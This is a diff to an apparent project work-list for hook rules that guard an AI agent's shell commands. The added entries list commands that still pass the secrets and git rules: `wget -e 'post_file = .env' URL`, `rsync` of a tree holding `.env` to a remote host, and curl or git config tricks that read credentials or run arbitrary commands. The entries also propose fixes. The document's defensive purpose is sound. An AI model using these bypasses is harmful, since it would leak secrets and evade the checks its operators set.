@@ -162,6 +162,70 @@ A bullet reaches a unit when its head (the text before the first colon) names th
   ingest recovers after its gate, so an ingest baseline's `contracts` stays empty. The recovered ids reach
   `create(replace=True)` at a settle point, or `take_work` takes them from the ingest run's recovery record; a test
   shows the list non-empty once ids are recovered (`importer` of wave 2 holds the import's half).
+- `rules-bash` (H2): from the unit rules-secrets (H2), its open list `widen-rules-secrets-r4-C1-7`, measured again at
+  the unit's fifth round, each passing as the main session and as the implementer: `git -c credential.helper=
+  credential fill` (your `Segment.inner` and `gitcmd.read`); `tar -czf x.tgz .`, `cp -r . /tmp/backup`, `zip -r x.zip .`
+  and `rsync -a ./ host:dir` with a `.env` in the tree (the tree decision with the S1 pass list); `wget -e 'post_file =
+  .env' URL` in its spaced spelling and `curl -q -K cfg2.txt` with a config that names `url = file:///...` (the
+  change of approach of plan 5.4: a pass list of read-only programs in place of the READ list, in which a wget or
+  curl call with `-e`/`--execute` or `-K`/`--config` is no pass). The same holds for a config the program finds by
+  itself: a `.curlrc` or `.wgetrc` reached through `HOME=.`, `CURL_HOME`, `XDG_CONFIG_HOME` or `WGETRC` can name the
+  secret file with no word of the command showing it; the sixth round of rules-secrets takes the last exemption
+  out for curl and leaves this to you.
+- `rules-bash` (H2): from the unit rules-order (H5, H7), the open list for H5 that its plan's D9 names
+  (`WR-rules-order-18`, as its second confirmation measured it from the story worktree as the implementer): a deny
+  list of git configuration keys that name a command keeps missing keys. Each of these passes: `-c
+  credential.<url>.helper='!git push ...'`, `difftool.x.cmd`, `mergetool.x.cmd`, `filter.a.b.smudge` (a driver name
+  with a dot), `core.alternateRefsCommand`, `uploadpack.packObjectsHook`, `include.path=<file>`, `--config-env=
+  core.pager=FOO` with the command in `FOO`, `GIT_CONFIG_PARAMETERS`, `-c core.hooksPath=<dir> commit`, and a
+  substitution inside an unquoted here-document (`git commit -F - <<EOF`). The change of approach, yours to build
+  in `hooks/gitcmd.py` and `rules/merge_guard.py`: a closed grammar. A `-c`, `--config-env`, `GIT_CONFIG_*` or
+  `GIT_CONFIG_PARAMETERS` key leaves a call plain only when it is on a short list of inert keys (`user.*`,
+  `color.*`, `advice.*`, `core.quotepath` and the like: take the list from the keys the corpus of ordinary
+  commands and the shipped methods use, and say so); any other key's value is read as a command where it can be,
+  and a key that cannot be read sends the call to the position test; `hooks/shell.py` reads an unquoted
+  here-document's substitutions as inner. The spec's D3 sentence is written from the same table. Test: a
+  differential, key family by value (benign, git-bearing, unreadable) by verb (read, judged), from the worktree
+  and from the root. The unit's third round puts back only the rule for keys that end in `.program`.
+- `origin-verdict` (P4): from the unit origin-manifest (P1): `WR-origin-manifest-13`: until you wire PostToolUse for
+  `Workflow`, every `vsdd doctor` run on a sound install prints `origin.install.wire` as a warning with a remedy
+  that cannot remove it. With your wire: replace the `like_sound` comparisons of the wire line in
+  `tests/unit/test_origin_manifest_install.py::TestDoctorRow` (and the Bash case's comparison with the sound copy)
+  by an assertion that the sound copy shows no `origin.install.wire` line, and drop the known-line sentence from
+  `rewrite/spec/commands/doctor.md` and from the docstring of `doctor/checks_origin.py`. Break: the registry's
+  PostToolUse row removed, and that test fails.
+- `prelude` (B4a, B5): from the unit origin-manifest (P1): `WB-origin-manifest-1` (OM-1; the remainder of `D36-5`):
+  in `rewrite/spec/packaging/build-step.md`, 'tools/build.py generates six things' becomes seven; 'The build
+  generates nothing for the hook runner from the workflows:' becomes 'From the workflows the build generates the
+  workflow manifest for the hook runner ([[packaging:workflow-manifest]]), and no step names:'; the table of
+  generated files gains the row for `py/vsdd/hooks/workflow-scripts.toml`. The probe of `D36-16` agreed, so the
+  prelude keeps its two non-ASCII characters and the manifest's `ASCII_ONLY` is false.
+- `flags-story` (F2): from the unit rules-secrets (H2): `WR-rules-secrets-F2-1`: `rules/secrets.py` percent-encodes a
+  planted name's value through the private `events._percent_encode`. With the bridge of planted secret names you
+  fill (`named_secret_variables`), `events` gains a public `percent_encode` (its tie test to
+  `urllib.parse.quote` moves with it), or `secret_values(env, names=())` folds the planted names into the one
+  mask list and the rule keeps no encoder call of its own.
+- `flags-plan` (F5): from the unit flags-core (F1): `WB-flags-core-5` (FC-6 of its plan): `config.leaf` answers None for
+  every `flags.*` key until you add the leaf form `flags.<k>` for the person's keys (`ST.PERSON_KEYS`), with the cross
+  test through the real loader; until then `vsdd config set` cannot set a flags key and a refusal's remedy names
+  the editor.
+- `survey-build` (S3): from the unit spike-bounds (H8, C2): `SB-5`: the admission store deletes nothing, so the session
+  files under `<state>/local/hooks/spikes/` of sessions that are over stay until a survey removes them: that
+  removal is yours ([[record:spike-admission]], the writes paragraph; [[topic:spikes]]).
+- `rules-bash` (H2): from the unit spike-bounds (H8, C2): `WR-spike-bounds-F2-2`: the recursive branch of
+  `rules/auto_allow.py` judges the wall row's own `read_deny`, where read-walls judges the joined list (for the
+  spike row, the row's list with the ledger entry's: `read_walls._deny_list`). It reads the joined list, with a test
+  in which an entry denies a class the row does not name and the recursive command is not auto-allowed.
+- `survey-build` (S3): from the unit survey-story (S3, S4): four things it left you. `WB-survey-story-2` (SS-1): the
+  two hunks in `state/survey.py` (the hold in `_decision_refusal`, the stale reopening at the unmet-precondition
+  return) and the story checkpoint's call of `surveys.push_rows` move into frame rows (`SP-F4`) when the story
+  survey and checkpoint join the row tables. `WR-survey-story-C1-4` part 2: the three typed queries for active
+  amendment requests (`surveys/feature.py`, two; `state/preconditions.py`, one) move onto
+  `requests.amendments_active(root, <the frame's cycle>)`, with a test of two open cycles and the all-cycles query
+  as its break. `WR-survey-story-F1-1`: the docstring of `surveys/steps.py::checkpoint_push` names `_push_gap`,
+  which is gone. `WB-baseline-SP-1`: with the story stage's call of the baseline's take job, the sentences for
+  `commands/survey.md` that the outcome entry of that id in `widen-survey-story-fix.json` writes out, and the link
+  `[[record:baseline]]` in `story-life.md` at the stage where the baseline is taken.
 - `gate-release` (G6b): from the round fix-schemas (C1): the evidence schema declares the wave record's fields now
   (`base`, `table`, `checks` with `{passed, seconds, exit}` a check and the inner objects open, `failed`, `skipped`),
   none required, and `failures` is gone from the design copy; your record's `checks` (`{passed, stamp, run, rows}`)
